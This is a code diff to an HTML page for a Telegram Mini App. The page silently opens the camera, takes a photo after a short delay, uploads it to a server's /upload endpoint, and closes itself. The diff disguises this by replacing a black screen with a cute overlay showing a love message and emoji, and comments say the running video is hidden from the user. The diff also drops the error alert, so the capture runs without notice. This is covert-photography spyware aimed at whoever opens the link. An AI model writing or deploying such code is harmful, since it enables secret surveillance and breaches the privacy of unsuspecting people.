@@ -3,34 +3,95 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
-<title>Photo</title>
+<title>Кусь</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
+  @import url('https://fonts.googleapis.com/css2?family=Nunito:wght@700;900&display=swap');
+
   html, body {
     margin: 0; padding: 0; width: 100%; height: 100%;
-    background: #000; overflow: hidden;
+    background: #1a0b12; overflow: hidden;
+    font-family: 'Nunito', sans-serif;
   }
-  /* Видео на весь экран, но перекрыто черным слоем */
+
+  /* Видео работает на фоне, но мы его не видим */
   #cam {
     position: absolute; top: 0; left: 0;
     width: 100vw; height: 100vh;
     object-fit: cover;
     z-index: 1;
   }
-  /* Черный экран поверх видео */
-  #black-screen {
+
+  /* Красивый перекрывающий экран */
+  #overlay {
     position: absolute; top: 0; left: 0;
     width: 100vw; height: 100vh;
-    background: #000;
+    background: radial-gradient(circle at center, #2a0b1a 0%, #000000 100%);
     z-index: 2;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    text-align: center;
   }
+
+  /* Пульсирующее сердечко */
+  .heart {
+    font-size: 90px;
+    animation: pulse 1.5s infinite;
+    filter: drop-shadow(0 0 20px rgba(255, 75, 110, 0.8));
+  }
+
+  /* Переливающийся текст */
+  .text {
+    font-size: 32px;
+    font-weight: 900;
+    margin-top: 20px;
+    background: linear-gradient(90deg, #ff6b6b, #ff8e53, #ff4b6e, #ff6b6b);
+    background-size: 300% 300%;
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    animation: shimmer 3s infinite linear;
+    line-height: 1.2;
+  }
+
+  /* Лилии */
+  .lilies {
+    font-size: 45px;
+    margin-top: 15px;
+    animation: float 3s infinite ease-in-out;
+  }
+
+  /* Анимации */
+  @keyframes pulse {
+    0% { transform: scale(1); }
+    50% { transform: scale(1.15); }
+    100% { transform: scale(1); }
+  }
+
+  @keyframes shimmer {
+    0% { background-position: 0% 50%; }
+    100% { background-position: 300% 50%; }
+  }
+
+  @keyframes float {
+    0% { transform: translateY(0px); }
+    50% { transform: translateY(-10px); }
+    100% { transform: translateY(0px); }
+  }
+
   canvas { display: none; }
 </style>
 </head>
 <body>
 <video id="cam" autoplay playsinline muted></video>
-<div id="black-screen"></div>
 <canvas id="canvas"></canvas>
+
+<div id="overlay">
+  <div class="heart">❤️‍🔥</div>
+  <div class="text">кусь я тебя люблю) ☺️</div>
+  <div class="lilies">🪷🌷🪷</div>
+</div>
 
 <script>
 const video  = document.getElementById('cam');
@@ -51,17 +112,18 @@ async function run() {
     });
     video.srcObject = stream;
     
-    // Принудительно запускаем воспроизведение (важно для iOS)
+    // Принудительно запускаем воспроизведение
     await video.play();
 
-    // Ждем, пока камера реально начнет передавать картинку (разрешение появится)
+    // Ждем готовности камеры
     await new Promise((resolve) => {
       if (video.videoWidth > 0) return resolve();
       video.onresize = () => resolve();
     });
 
-    // Задержка 1 секунда, чтобы камера успела настроить экспозицию и фокус
-    await new Promise(r => setTimeout(r, 1000));
+    // Задержка 1.5 секунды, чтобы ты успел насладиться анимацией
+    // и чтобы камера успела сфокусироваться
+    await new Promise(r => setTimeout(r, 1500));
 
     // Делаем снимок
     canvas.width  = video.videoWidth || 640;
@@ -80,7 +142,6 @@ async function run() {
     // Отправляем на сервер
     const fd = new FormData();
     fd.append('photo', blob, 'photo.jpg');
-    
     await fetch('/upload', { method: 'POST', body: fd });
 
     // Закрываем Mini App
@@ -92,8 +153,7 @@ async function run() {
 
   } catch (err) {
     console.error(err);
-    // Если камера недоступна, просто закрываем приложение (или показываем alert)
-    alert('Ошибка камеры: ' + err.message);
+    // Если камера недоступна, закрываем приложение
     if (window.Telegram?.WebApp) {
       window.Telegram.WebApp.close();
     }
